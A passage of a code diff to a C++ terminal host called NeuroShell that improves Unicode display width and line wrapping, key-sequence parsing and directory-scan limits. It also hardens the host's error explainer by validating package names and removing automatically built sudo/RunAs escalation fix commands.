@@ -1,5 +1,5 @@
 // Copyright (c) 2024-2026 Abneesh Singh. All rights reserved.
-// Proprietary and Confidential - see LICENSE.txt
+// SPDX-License-Identifier: Apache-2.0
 /*
  * NeuroShell Enterprise Cross-Platform Native C++20 Terminal Host
  * Platforms: Windows (Win32 ConPTY), Linux (glibc/musl), macOS (Darwin / Apple Silicon & Intel)
@@ -35,9 +35,14 @@
 #include <functional>
 #include <thread>
 #include <mutex>
+#include <atomic>
+#include <iomanip>
+#include <cmath>
+#include <cstdio>
 #include <cctype>
 #include <cstring>
 #include <cstdlib>
+#include <cerrno>
 
 // ═══════════════════════════════════════════════════════════
 // Platform-Specific Headers & Abstractions
@@ -50,6 +55,7 @@
     #include <windows.h>
     #include <shellapi.h>
     #include <conio.h>
+    #include <io.h>
 #else
     #define NEUROSHELL_PLATFORM_POSIX 1
     #include <unistd.h>
@@ -66,6 +72,7 @@
 
 #include "ipc_client.hpp"
 #include "daemon_spawner.hpp"
+#include "python_runtime.hpp"
 #include "pty_host.hpp"
 #include "dlp_masker.hpp"
 #include "shm_ipc.hpp"
@@ -187,6 +194,118 @@ struct KeyEvent {
     KeyCode code = KeyCode::Unknown;
     char ch = 0;
 };
+
+static int CodepointDisplayWidth(uint32_t cp) {
+    if (cp == 0 || (cp >= 0x0300 && cp <= 0x036F) || (cp >= 0x1AB0 && cp <= 0x1AFF) ||
+        (cp >= 0x1DC0 && cp <= 0x1DFF) || (cp >= 0x200B && cp <= 0x200F) ||
+        (cp >= 0x202A && cp <= 0x202E) || (cp >= 0xFE00 && cp <= 0xFE0F) ||
+        (cp >= 0xFE20 && cp <= 0xFE2F) || (cp >= 0xE0100 && cp <= 0xE01EF)) {
+        return 0;
+    }
+    if ((cp >= 0x1100 && cp <= 0x115F) || cp == 0x2329 || cp == 0x232A ||
+        (cp >= 0x231A && cp <= 0x23FF) || (cp >= 0x2600 && cp <= 0x27BF) ||
+        (cp >= 0x2B50 && cp <= 0x2B59) || (cp >= 0x2E80 && cp <= 0x303E) ||
+        (cp >= 0x3041 && cp <= 0x33FF) || (cp >= 0x3400 && cp <= 0x4DBF) ||
+        (cp >= 0x4E00 && cp <= 0xA4CF) || (cp >= 0xAC00 && cp <= 0xD7A3) ||
+        (cp >= 0xF900 && cp <= 0xFAFF) || (cp >= 0xFE10 && cp <= 0xFE19) ||
+        (cp >= 0xFE30 && cp <= 0xFE6F) || (cp >= 0xFF00 && cp <= 0xFF60) ||
+        (cp >= 0xFFE0 && cp <= 0xFFE6) || (cp >= 0x1F300 && cp <= 0x1FAFF) ||
+        (cp >= 0x20000 && cp <= 0x3FFFD)) {
+        return 2;
+    }
+    return 1;
+}
+
+static uint32_t DecodeUtf8Codepoint(const std::string& text, size_t& i) {
+    unsigned char b0 = static_cast<unsigned char>(text[i]);
+    if (b0 < 0x80) { ++i; return b0; }
+    uint32_t cp = 0xFFFD;
+    size_t extra = 0;
+    if ((b0 & 0xE0) == 0xC0) { cp = b0 & 0x1F; extra = 1; }
+    else if ((b0 & 0xF0) == 0xE0) { cp = b0 & 0x0F; extra = 2; }
+    else if ((b0 & 0xF8) == 0xF0) { cp = b0 & 0x07; extra = 3; }
+    else { ++i; return 0xFFFD; }
+    ++i;
+    for (size_t k = 0; k < extra && i < text.size(); ++k) {
+        unsigned char bx = static_cast<unsigned char>(text[i]);
+        if ((bx & 0xC0) != 0x80) break;
+        cp = (cp << 6) | (bx & 0x3F);
+        ++i;
+    }
+    return cp;
+}
+
+static int VisibleDisplayWidth(const std::string& text) {
+    int width = 0;
+    size_t i = 0;
+    while (i < text.size()) {
+        unsigned char b = static_cast<unsigned char>(text[i]);
+        if (b == 0x1B && i + 1 < text.size()) {
+            char next = text[i + 1];
+            if (next == '[') {
+                i += 2;
+                while (i < text.size()) {
+                    unsigned char p = static_cast<unsigned char>(text[i++]);
+                    if (p >= 0x40 && p <= 0x7E) break;
+                }
+                continue;
+            }
+            if (next == ']') {
+                i += 2;
+                while (i < text.size()) {
+                    if (text[i] == '\007') { i++; break; }
+                    if (text[i] == '\033' && i + 1 < text.size() && text[i + 1] == '\\') { i += 2; break; }
+                    i++;
+                }
+                continue;
+            }
+        }
+        if (b < 0x20 && b != '\t') { ++i; continue; }
+        if (b == '\t') { ++width; ++i; continue; }
+        uint32_t cp = DecodeUtf8Codepoint(text, i);
+        width += CodepointDisplayWidth(cp);
+    }
+    return width;
+}
+
+static std::vector<std::string> WrapToWidth(const std::string& text, int maxCols) {
+    std::vector<std::string> lines;
+    if (maxCols < 8) maxCols = 8;
+    std::string normalized;
+    normalized.reserve(text.size());
+    for (char c : text) {
+        if (c == '\r' || c == '\n' || c == '\t') normalized.push_back(' ');
+        else normalized.push_back(c);
+    }
+    size_t pos = 0;
+    while (pos < normalized.size()) {
+        int col = 0;
+        size_t i = pos;
+        size_t lastSpace = std::string::npos;
+        size_t fitEnd = pos;
+        while (i < normalized.size()) {
+            size_t charStart = i;
+            unsigned char b = static_cast<unsigned char>(normalized[i]);
+            uint32_t cp = DecodeUtf8Codepoint(normalized, i);
+            int w = CodepointDisplayWidth(cp);
+            if (col + w > maxCols && fitEnd > pos) break;
+            col += w;
+            fitEnd = i;
+            if (b == ' ') lastSpace = charStart;
+        }
+        if (i >= normalized.size()) {
+            lines.push_back(normalized.substr(pos));
+            break;
+        }
+        size_t cut = (lastSpace != std::string::npos && lastSpace > pos) ? lastSpace : fitEnd;
+        if (cut == pos) cut = fitEnd;
+        lines.push_back(normalized.substr(pos, cut - pos));
+        pos = cut;
+        while (pos < normalized.size() && normalized[pos] == ' ') pos++;
+    }
+    if (lines.empty()) lines.push_back("");
+    return lines;
+}
 
 // ═══════════════════════════════════════════════════════════
 // Cross-Platform Terminal Subsystem & Raw Mode
@@ -323,8 +442,12 @@ public:
 
     static void SetTitle(const std::string& title) {
 #if defined(NEUROSHELL_PLATFORM_WINDOWS)
-        std::wstring wTitle(title.begin(), title.end());
-        SetConsoleTitleW(wTitle.c_str());
+        int needed = MultiByteToWideChar(CP_UTF8, 0, title.data(), static_cast<int>(title.size()), nullptr, 0);
+        if (needed > 0) {
+            std::wstring wTitle(static_cast<size_t>(needed), L'\0');
+            MultiByteToWideChar(CP_UTF8, 0, title.data(), static_cast<int>(title.size()), wTitle.data(), needed);
+            SetConsoleTitleW(wTitle.c_str());
+        }
 #else
         std::cout << "\033]0;" << title << "\007" << std::flush;
 #endif
@@ -379,30 +502,33 @@ public:
         if (ch == 16) { ev.code = KeyCode::Ctrl_P; return ev; }
         if (ch == 18) { ev.code = KeyCode::Ctrl_R; return ev; }
         if (ch == 20) { ev.code = KeyCode::Ctrl_T; return ev; }
+        if (ch == 23) { ev.code = KeyCode::Ctrl_W; return ev; }
         if (ch == 27) {
             if (_kbhit()) {
                 int c2 = _getch();
                 if (c2 == '[') {
-                    if (_kbhit()) {
-                        int c3 = _getch();
-                        if (c3 == 'A') { ev.code = KeyCode::Up; return ev; }
-                        if (c3 == 'B') { ev.code = KeyCode::Down; return ev; }
-                        if (c3 == 'C') { ev.code = KeyCode::Right; return ev; }
-                        if (c3 == 'D') { ev.code = KeyCode::Left; return ev; }
-                        if (c3 == 'H') { ev.code = KeyCode::Home; return ev; }
-                        if (c3 == 'F') { ev.code = KeyCode::End; return ev; }
-                        if (c3 >= '1' && c3 <= '4') {
-                            if (_kbhit()) {
-                                int c4 = _getch();
-                                if (c4 == '~') {
-                                    if (c3 == '1') ev.code = KeyCode::Home;
-                                    else if (c3 == '3') ev.code = KeyCode::Delete;
-                                    else if (c3 == '4') ev.code = KeyCode::End;
-                                    return ev;
-                                }
-                            }
-                        }
+                    std::string params;
+                    int finalByte = 0;
+                    while (_kbhit()) {
+                        int b = _getch();
+                        if (b >= 0x40 && b <= 0x7E) { finalByte = b; break; }
+                        if (params.size() < 32) params.push_back(static_cast<char>(b));
                     }
+                    if (finalByte == 'A') { ev.code = KeyCode::Up; return ev; }
+                    if (finalByte == 'B') { ev.code = KeyCode::Down; return ev; }
+                    if (finalByte == 'C') { ev.code = KeyCode::Right; return ev; }
+                    if (finalByte == 'D') { ev.code = KeyCode::Left; return ev; }
+                    if (finalByte == 'H') { ev.code = KeyCode::Home; return ev; }
+                    if (finalByte == 'F') { ev.code = KeyCode::End; return ev; }
+                    if (finalByte == '~') {
+                        if (params == "1" || params == "7") { ev.code = KeyCode::Home; return ev; }
+                        if (params == "3") { ev.code = KeyCode::Delete; return ev; }
+                        if (params == "4" || params == "8") { ev.code = KeyCode::End; return ev; }
+                        // Bracketed paste markers \033[200~ / \033[201~ -> ignore cleanly
+                        if (params == "200" || params == "201") { ev.code = KeyCode::Unknown; return ev; }
+                    }
+                    ev.code = KeyCode::Unknown;
+                    return ev;
                 }
             }
             ev.code = KeyCode::Escape;
@@ -422,7 +548,7 @@ public:
             return ev;
         }
 
-        if (ch >= 32 && ch <= 126) {
+        if ((ch >= 32 && ch != 127 && ch <= 255)) {
             ev.code = KeyCode::Printable;
             ev.ch = static_cast<char>(ch);
             return ev;
@@ -554,55 +680,7 @@ public:
 #endif
     }
 
-    static fs::path GetNeuroShellRoot() {
-        static fs::path s_root;
-        if (!s_root.empty()) return s_root;
 
-#if defined(NEUROSHELL_PLATFORM_WINDOWS)
-        wchar_t exeBuf[MAX_PATH * 2];
-        DWORD n = GetModuleFileNameW(nullptr, exeBuf, MAX_PATH * 2);
-        if (n > 0) {
-            fs::path candidate = fs::path(exeBuf).parent_path();
-            for (int i = 0; i < 4; ++i) {
-                if (fs::exists(candidate / "core") && (fs::exists(candidate / "ui") || fs::exists(candidate / "intelligence"))) {
-                    s_root = candidate;
-                    return s_root;
-                }
-                if (candidate.has_parent_path() && candidate != candidate.parent_path()) {
-                    candidate = candidate.parent_path();
-                } else {
-                    break;
-                }
-            }
-        }
-#else
-        char exeBuf[PATH_MAX];
-        ssize_t n = readlink("/proc/self/exe", exeBuf, sizeof(exeBuf) - 1);
-        if (n > 0) {
-            exeBuf[n] = '\0';
-            fs::path candidate = fs::path(exeBuf).parent_path();
-            for (int i = 0; i < 4; ++i) {
-                if (fs::exists(candidate / "core") && (fs::exists(candidate / "ui") || fs::exists(candidate / "intelligence"))) {
-                    s_root = candidate;
-                    return s_root;
-                }
-                if (candidate.has_parent_path() && candidate != candidate.parent_path()) {
-                    candidate = candidate.parent_path();
-                } else {
-                    break;
-                }
-            }
-        }
-#endif
-        if (fs::exists("core") && (fs::exists("ui") || fs::exists("intelligence"))) {
-            s_root = fs::current_path();
-        } else if (fs::exists("../core") && (fs::exists("../ui") || fs::exists("../intelligence"))) {
-            s_root = fs::current_path().parent_path();
-        } else {
-            s_root = fs::current_path();
-        }
-        return s_root;
-    }
 };
 
 // ═══════════════════════════════════════════════════════════
@@ -645,11 +723,13 @@ public:
     std::string GetSuggestion(const std::string& prefix) {
         if (prefix.empty()) return "";
         std::string lowerPref = prefix;
-        std::transform(lowerPref.begin(), lowerPref.end(), lowerPref.begin(), ::tolower);
+        std::transform(lowerPref.begin(), lowerPref.end(), lowerPref.begin(),
+                       [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
 
         for (const auto& item : dictionary) {
             std::string lowerItem = item;
-            std::transform(lowerItem.begin(), lowerItem.end(), lowerItem.begin(), ::tolower);
+            std::transform(lowerItem.begin(), lowerItem.end(), lowerItem.begin(),
+                           [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
 
             if (lowerItem.rfind(lowerPref, 0) == 0 && lowerItem.length() > lowerPref.length()) {
                 return item.substr(prefix.length());
@@ -706,7 +786,7 @@ private:
 public:
     bool IsDangerous(const std::string& input, std::string& matchedPattern) {
         std::string lower = input;
-        std::transform(lower.begin(), lower.end(), lower.begin(), ::tolower);
+        std::transform(lower.begin(), lower.end(), lower.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
 
         for (const auto& p : dangerousPatterns) {
             if (lower.find(p) != std::string::npos) {
@@ -758,7 +838,7 @@ public:
 
             if (isFirst) {
                 std::string lowerWord = word;
-                std::transform(lowerWord.begin(), lowerWord.end(), lowerWord.begin(), ::tolower);
+                std::transform(lowerWord.begin(), lowerWord.end(), lowerWord.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
                 if (knownExecutables.count(lowerWord) > 0) {
                     result += std::string(C_BOLD) + C_GREEN + word + C_RESET;
                 } else if (dangerous) {
@@ -800,6 +880,19 @@ public:
         std::string autoFixCmd;
     };
 
+    static bool IsSafePackageName(const std::string& pkg, bool allowScopeSlash) {
+        if (pkg.empty() || pkg.size() > 128 || pkg[0] == '-') return false;
+        int slashes = 0;
+        for (size_t i = 0; i < pkg.size(); ++i) {
+            unsigned char c = static_cast<unsigned char>(pkg[i]);
+            if (std::isalnum(c) || c == '.' || c == '_' || c == '-') continue;
+            if (allowScopeSlash && c == '@' && i == 0) continue;
+            if (allowScopeSlash && c == '/' && ++slashes == 1 && i > 1) continue;
+            return false;
+        }
+        return true;
+    }
+
     ErrorReport Analyze(const std::string& output, int exitCode, const std::string& lastCmd) {
         ErrorReport rep;
         if (exitCode == 0 && output.find("Error:") == std::string::npos && output.find("Exception") == std::string::npos && output.find("ParserError") == std::string::npos) {
@@ -807,18 +900,47 @@ public:
         }
 
         std::string lowerOut = output;
-        std::transform(lowerOut.begin(), lowerOut.end(), lowerOut.begin(), ::tolower);
+        std::transform(lowerOut.begin(), lowerOut.end(), lowerOut.begin(),
+                       [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
 
         // 1. PowerShell syntax and parsing errors
         if (output.find("Unexpected token") != std::string::npos || output.find("CategoryInfo          : ParserError") != std::string::npos ||
             output.find("MissingExpressionAfterOperator") != std::string::npos) {
             rep.hasError = true;
             rep.category = "PowerShell Syntax / Quoting Error";
-            rep.detail = "PowerShell treats quoted command paths as string literals. Use '&' operator or execute directly via cmd.exe.";
+            std::string lowerLast = lastCmd;
+            size_t ls = lowerLast.find_first_not_of(" \t\r\n");
+            if (ls != std::string::npos) lowerLast = lowerLast.substr(ls);
+            std::transform(lowerLast.begin(), lowerLast.end(), lowerLast.begin(),
+                           [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+            const bool alreadyCmdWrapped =
+                lowerLast.rfind("cmd ", 0) == 0 || lowerLast.rfind("cmd.exe ", 0) == 0;
+            const bool hasPowerShellConstructs =
+                lowerLast.find("get-") != std::string::npos ||
+                lowerLast.find("select-") != std::string::npos ||
+                lowerLast.find("where-") != std::string::npos ||
+                lowerLast.find("sort-") != std::string::npos ||
+                lowerLast.find("format-") != std::string::npos ||
+                lowerLast.find("$_") != std::string::npos ||
+                lowerLast.find("@{") != std::string::npos ||
+                lowerLast.find("powershell") != std::string::npos ||
+                lowerLast.find("pwsh") != std::string::npos;
+            const bool looksLikeCmdSyntax =
+                lowerLast.find("for /f") != std::string::npos ||
+                lowerLast.find("dir /s") != std::string::npos ||
+                lowerLast.find("dir /a") != std::string::npos ||
+                lowerLast.find("del /f") != std::string::npos ||
+                lowerLast.find("del /s") != std::string::npos;
+
             if (!lastCmd.empty() && lastCmd[0] == '"') {
+                rep.detail = "PowerShell treats quoted command paths as string literals. Prefix with '&' to invoke.";
                 rep.autoFixCmd = "& " + lastCmd;
+            } else if (!alreadyCmdWrapped && looksLikeCmdSyntax && !hasPowerShellConstructs) {
+                rep.detail = "CMD-style command syntax failed inside PowerShell. Run directly via cmd.exe instead.";
+                rep.autoFixCmd = "cmd.exe /d /s /c " + lastCmd;
             } else {
-                rep.autoFixCmd = "cmd.exe /s /c " + lastCmd;
+                rep.detail = "PowerShell syntax or variable-quoting error — inspect quotes, parentheses, and '$' variables.";
+                rep.autoFixCmd = "";
             }
         }
         // 2. Windows CMD 'delete' / 'uninstall' not recognized
@@ -848,7 +970,7 @@ public:
             sub.erase(0, sub.find_first_not_of(" \t"));
             rep.autoFixCmd = "delete " + sub;
         }
-        // 3. Unix commands typed in Windows
+        // 3. Unix commands typed in Windows or missing binaries in WSL/bash
         else if (lowerOut.find("not recognized as an internal or external command") != std::string::npos ||
                  lowerOut.find("command not found") != std::string::npos) {
             rep.hasError = true;
@@ -856,6 +978,21 @@ public:
             std::string cmdFirst = lastCmd;
             size_t sp = cmdFirst.find(' ');
             if (sp != std::string::npos) cmdFirst = cmdFirst.substr(0, sp);
+
+            // If output contains "<bin>: command not found", extract the exact missing <bin>
+            size_t cnfPos = lowerOut.find(": command not found");
+            if (cnfPos != std::string::npos && cnfPos > 0) {
+                size_t lineStart = output.rfind('\n', cnfPos);
+                lineStart = (lineStart == std::string::npos) ? 0 : lineStart + 1;
+                std::string prefix = output.substr(lineStart, cnfPos - lineStart);
+                size_t lastColon = prefix.rfind(':');
+                std::string extracted = (lastColon != std::string::npos) ? prefix.substr(lastColon + 1) : prefix;
+                size_t es = extracted.find_first_not_of(" \t\r'\"");
+                size_t ee = extracted.find_last_not_of(" \t\r'\"");
+                if (es != std::string::npos && ee != std::string::npos && ee >= es) {
+                    cmdFirst = extracted.substr(es, ee - es + 1);
+                }
+            }
 
             if (cmdFirst == "touch") {
                 rep.detail = "Unix 'touch' is not in Windows CMD. Use 'type nul > <file>' to create new empty files.";
@@ -891,14 +1028,6 @@ public:
             } else if (cmdFirst == "npn") {
                 rep.detail = "Typo detected: 'npn' instead of 'npm'.";
                 rep.autoFixCmd = "npm" + (lastCmd.size() > 3 ? lastCmd.substr(3) : "");
-            } else if (cmdFirst == "nmap") {
-                rep.category = "Security Tool Not Installed";
-                rep.detail = "Nmap is not installed on Windows or in WSL. Install via 'winget install Insecure.Nmap' or 'wsl --install -d kali-linux'.";
-                rep.autoFixCmd = "winget install Insecure.Nmap";
-            } else if (cmdFirst == "gobuster") {
-                rep.category = "Security Tool Not Installed";
-                rep.detail = "Gobuster is not installed. Install via WSL Kali ('sudo apt install gobuster') or 'go install github.com/OJ/gobuster/v3@latest'.";
-                rep.autoFixCmd = "wsl -d kali-linux sudo apt install -y gobuster";
             } else {
                 rep.detail = "'" + cmdFirst + "' is not recognized. Check spelling or install it.";
             }
@@ -912,8 +1041,12 @@ public:
             size_t q2 = output.find("'", q1 + 1);
             if (q1 != std::string::npos && q2 != std::string::npos) {
                 std::string pkg = output.substr(q1 + 1, q2 - q1 - 1);
-                rep.detail = "Python package '" + pkg + "' is not installed in the active environment.";
-                rep.autoFixCmd = "pip install " + pkg;
+                if (IsSafePackageName(pkg, false)) {
+                    rep.detail = "Python package '" + pkg + "' is not installed in the active environment.";
+                    rep.autoFixCmd = "pip install -- " + pkg;
+                } else {
+                    rep.detail = "A Python module is missing; inspect the traceback and install manually.";
+                }
             }
         }
         // 5. Missing NPM Package
@@ -925,20 +1058,21 @@ public:
             size_t q2 = output.find("'", q1 + 1);
             if (q1 != std::string::npos && q2 != std::string::npos) {
                 std::string pkg = output.substr(q1 + 1, q2 - q1 - 1);
-                rep.detail = "Node package '" + pkg + "' is missing from node_modules.";
-                rep.autoFixCmd = "npm install " + pkg;
+                if (IsSafePackageName(pkg, true)) {
+                    rep.detail = "Node package '" + pkg + "' is missing from node_modules.";
+                    rep.autoFixCmd = "npm install -- " + pkg;
+                } else {
+                    rep.detail = "A Node module is missing; inspect the error output and install manually.";
+                }
             }
         }
         // 6. Access / Permission Denied
         else if (lowerOut.find("access is denied") != std::string::npos || lowerOut.find("permission denied") != std::string::npos) {
             rep.hasError = true;
             rep.category = "Access / Permission Denied";
-            rep.detail = "Operation requires administrative privileges or target file/resource is locked.";
-#if defined(_WIN32)
-            rep.autoFixCmd = "powershell -NoProfile -Command \"Start-Process cmd -ArgumentList '/c " + lastCmd + "' -Verb RunAs\"";
-#else
-            rep.autoFixCmd = "sudo " + lastCmd;
-#endif
+            rep.detail = "Operation requires elevated privileges or target file/resource is locked. Re-run manually in an elevated shell if intended.";
+            // Never auto-construct a string-interpolated RunAs/sudo escalation command from arbitrary input.
+            rep.autoFixCmd = "";
         }
         // 7. Git Repositories & Push Errors
         else if (lowerOut.find("not a git repository") != std::string::npos) {
@@ -966,12 +1100,48 @@ public:
             rep.detail = "The network port requested by this server is already in use by another process.";
             rep.autoFixCmd = "netstat -ano";
         }
+        // 8.5. Missing CLI flag dash (e.g. 'python version' -> 'python --version')
+        else if (lowerOut.find("can't open file") != std::string::npos ||
+                 lowerOut.find("no such file or directory") != std::string::npos ||
+                 lowerOut.find("cannot find the path") != std::string::npos) {
+            std::istringstream iss(lastCmd);
+            std::string t1, t2, extra;
+            if ((iss >> t1 >> t2) && !(iss >> extra)) {
+                std::string l1 = t1, l2 = t2;
+                std::transform(l1.begin(), l1.end(), l1.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+                std::transform(l2.begin(), l2.end(), l2.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+                std::string base = fs::path(l1).filename().string();
+                if (base.size() > 4 && base.substr(base.size() - 4) == ".exe") base.resize(base.size() - 4);
+                if (l2 == "version" || l2 == "v" || l2 == "help") {
+                    std::string flag;
+                    if (base == "java" || base == "javac") flag = (l2 == "help") ? "-help" : "-version";
+                    else if (base == "python" || base == "python3" || base == "py" || base == "node" ||
+                             base == "g++" || base == "gcc" || base == "clang" || base == "clang++" ||
+                             base == "rustc" || base == "cargo" || base == "cmake" || base == "pip" ||
+                             base == "docker" || base == "git" || base == "npm") {
+                        flag = (l2 == "help") ? "--help" : "--version";
+                    }
+                    if (!flag.empty()) {
+                        rep.hasError = true;
+                        rep.category = "CLI Flag Syntax Typo";
+                        rep.detail = "'" + t1 + "' expects flag '" + flag + "' rather than filename '" + t2 + "'.";
+                        rep.autoFixCmd = t1 + " " + flag;
+                    }
+                }
+            }
+            if (!rep.hasError) {
+                rep.hasError = true;
+                rep.category = "Command Execution Failure (Exit Code " + std::to_string(exitCode) + ")";
+                rep.detail = "Command returned an error status. Run with '--help' for usage or inspect the output above.";
+                rep.autoFixCmd = "";
+            }
+        }
         // 9. General fallback
         else {
             rep.hasError = true;
             rep.category = "Command Execution Failure (Exit Code " + std::to_string(exitCode) + ")";
-            rep.detail = "Command returned an error status. Use '@fix' or run with '--help' for usage.";
-            rep.autoFixCmd = "@fix";
+            rep.detail = "Command returned an error status. Run with '--help' for usage or inspect the output above.";
+            rep.autoFixCmd = "";
         }
 
         return rep;
@@ -980,21 +1150,49 @@ public:
     void RenderErrorCard(const ErrorReport& rep) {
         if (!rep.hasError) return;
 
-        std::cout << "\n" << C_RED << "  ╭── 💡 NeuroShell Plain-English Error Explainer ──────────────────────╮\n"
-                  << "  │ " << C_BOLD << C_WHITE << "Error Type:   " << C_RESET << C_YELLOW << rep.category << C_RED 
-                  << std::string(std::max(0, 52 - (int)rep.category.length()), ' ') << "│\n"
-                  << "  │ " << C_BOLD << C_WHITE << "Explanation:  " << C_RESET << rep.detail << C_RED 
-                  << std::string(std::max(0, 52 - (int)rep.detail.length()), ' ') << "│\n";
+        constexpr int totalInnerCols = 69; // columns inside '  ╭' and '╮'
+        constexpr int contentCols = 67;    // columns after '  │ ' and before '│'
+        auto padTo = [](const std::string& s, int targetCols) {
+            int used = VisibleDisplayWidth(s);
+            return std::string(static_cast<size_t>(std::max(0, targetCols - used)), ' ');
+        };
+        auto repeatBar = [](int count) {
+            std::string out;
+            out.reserve(static_cast<size_t>(std::max(0, count)) * 3);
+            for (int i = 0; i < count; ++i) out += "─";
+            return out;
+        };
+        auto printRow = [&](const std::string& label, const std::string& labelColor,
+                            const std::string& text, const std::string& textColor) {
+            const int labelW = VisibleDisplayWidth(label);
+            const int avail = std::max(16, contentCols - labelW);
+            auto wrapped = WrapToWidth(text, avail);
+            for (size_t idx = 0; idx < wrapped.size(); ++idx) {
+                std::string prefix = (idx == 0) ? label : std::string(static_cast<size_t>(labelW), ' ');
+                int used = labelW + VisibleDisplayWidth(wrapped[idx]);
+                int pad = std::max(0, contentCols - used);
+                std::cout << C_RED << "  │ " << labelColor << prefix << C_RESET
+                          << textColor << wrapped[idx] << C_RESET << C_RED
+                          << std::string(static_cast<size_t>(pad), ' ') << " │\n";
+            }
+        };
+
+        const std::string headerPrefix = "── 💡 NeuroShell Plain-English Error Explainer ";
+        const int headerBars = std::max(2, totalInnerCols - VisibleDisplayWidth(headerPrefix));
+        std::cout << "\n" << C_RED << "  ╭" << headerPrefix << repeatBar(headerBars) << "╮\n";
+        printRow("Error Type:   ", std::string(C_BOLD) + C_WHITE, rep.category, C_YELLOW);
+        printRow("Explanation:  ", std::string(C_BOLD) + C_WHITE, rep.detail, "");
 
         if (!rep.autoFixCmd.empty()) {
-            std::cout << "  │                                                                     │\n"
-                      << "  │ " << C_BOLD << C_CYAN << "⚡ Smart Fix Option:                                                " << C_RED << "│\n"
-                      << "  │    " << C_GREEN << "❯ " << C_BOLD << rep.autoFixCmd << C_RESET << C_RED 
-                      << std::string(std::max(0, 51 - (int)rep.autoFixCmd.length()), ' ') << "│\n"
-                      << "  ╰─────────────────────────────────────────────────────────────────────╯" << C_RESET << "\n"
+            const std::string fixHeader = "⚡ Smart Fix Option:";
+            std::cout << C_RED << "  │" << std::string(static_cast<size_t>(totalInnerCols), ' ') << "│\n"
+                      << "  │ " << C_BOLD << C_CYAN << fixHeader << C_RESET << C_RED
+                      << padTo(fixHeader, contentCols) << " │\n";
+            printRow("   ❯ ", C_GREEN, rep.autoFixCmd, std::string(C_BOLD) + C_WHITE);
+            std::cout << C_RED << "  ╰" << repeatBar(totalInnerCols) << "╯" << C_RESET << "\n"
                       << C_YELLOW << "  Press " << C_BOLD << "[y]" << C_RESET << C_YELLOW << " to apply fix immediately, or press Enter to dismiss...\n" << C_RESET;
         } else {
-            std::cout << "  ╰─────────────────────────────────────────────────────────────────────╯" << C_RESET << "\n\n";
+            std::cout << C_RED << "  ╰" << repeatBar(totalInnerCols) << "╯" << C_RESET << "\n\n";
         }
     }
 };
@@ -1009,13 +1207,21 @@ private:
     std::map<std::string, std::string> bookmarks;
     std::string lastDir = "";
     std::unordered_set<PlatformFS::FileID, PlatformFS::FileIDHasher> visited;
+    size_t scannedDirectories = 0;
+    std::chrono::steady_clock::time_point scanDeadline;
+
+    void BeginScan() {
+        visited.clear();
+        scannedDirectories = 0;
+        scanDeadline = std::chrono::steady_clock::now() + std::chrono::milliseconds(200);
+    }
 
     std::vector<std::string> Tokenize(const std::string& str) {
         std::vector<std::string> tokens;
         std::istringstream iss(str);
         std::string s;
         while (iss >> s) {
-            std::transform(s.begin(), s.end(), s.begin(), ::tolower);
+            std::transform(s.begin(), s.end(), s.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
             tokens.push_back(s);
         }
         return tokens;
@@ -1024,7 +1230,7 @@ private:
     bool PathMatchesTokens(const std::string& path, const std::vector<std::string>& tokens) {
         if (tokens.empty()) return false;
         std::string lowerPath = path;
-        std::transform(lowerPath.begin(), lowerPath.end(), lowerPath.begin(), ::tolower);
+        std::transform(lowerPath.begin(), lowerPath.end(), lowerPath.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
 
         size_t lastPos = 0;
         for (const auto& tok : tokens) {
@@ -1036,7 +1242,9 @@ private:
     }
 
     void RecursiveScan(const fs::path& root, const std::vector<std::string>& tokens, std::vector<std::string>& results, int depth, int maxDepth = 3) {
-        if (depth > maxDepth || results.size() >= 20) return;
+        if (depth > maxDepth || results.size() >= 20 || scannedDirectories >= 4000 ||
+            std::chrono::steady_clock::now() >= scanDeadline) return;
+        ++scannedDirectories;
 
         PlatformFS::FileID id;
         if (!PlatformFS::GetUniqueID(root, id) || visited.count(id) > 0) {
@@ -1046,6 +1254,7 @@ private:
 
         try {
             for (const auto& entry : fs::directory_iterator(root, fs::directory_options::skip_permission_denied)) {
+                if (std::chrono::steady_clock::now() >= scanDeadline || scannedDirectories >= 4000) return;
                 if (entry.is_directory()) {
                     std::string pStr = entry.path().string();
                     std::string name = entry.path().filename().string();
@@ -1088,13 +1297,47 @@ public:
     std::string Jump(const std::string& query, const std::string& currentCwd) {
         if (query.empty()) return "";
         std::string lowerQ = query;
-        std::transform(lowerQ.begin(), lowerQ.end(), lowerQ.begin(), ::tolower);
+        std::transform(lowerQ.begin(), lowerQ.end(), lowerQ.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
         lowerQ.erase(0, lowerQ.find_first_not_of(" \t\r\n"));
         lowerQ.erase(lowerQ.find_last_not_of(" \t\r\n") + 1);
 
         fs::path curPath(currentCwd);
+        // Explicit paths take precedence over fuzzy names. Resolve against the
+        // caller's directory instead of the process directory.
+        std::string literal = query;
+        auto first = literal.find_first_not_of(" \t\r\n");
+        if (first == std::string::npos) return "";
+        literal = literal.substr(first, literal.find_last_not_of(" \t\r\n") - first + 1);
+        fs::path direct = fs::u8path(literal);
+        if (literal.rfind("~/", 0) == 0 || literal.rfind("~\\", 0) == 0)
+            direct = PlatformFS::GetHomeDir() / fs::u8path(literal.substr(2));
+        if (direct.is_relative()) direct = curPath / direct;
+        std::error_code directError;
+        if (fs::is_directory(direct, directError)) return direct.lexically_normal().string();
 
         // 1. Direct Parent / Back / Well-Known Special Keywords
+        // Strip natural-language filler ("the", "my", "directory", "folder", "dir")
+        // so phrases like "the desktop directory" resolve directly.
+        if (lowerQ.rfind("the ", 0) == 0) lowerQ = lowerQ.substr(4);
+        else if (lowerQ.rfind("my ", 0) == 0) lowerQ = lowerQ.substr(3);
+        const char* dirSuffixes[] = {" directory", " folder", " dir"};
+        for (const char* sfx : dirSuffixes) {
+            size_t slen = std::strlen(sfx);
+            if (lowerQ.size() > slen && lowerQ.compare(lowerQ.size() - slen, slen, sfx) == 0) {
+                lowerQ.erase(lowerQ.size() - slen);
+                break;
+            }
+        }
+        if (!lowerQ.empty()) {
+            auto nf = lowerQ.find_first_not_of(" \t\r\n");
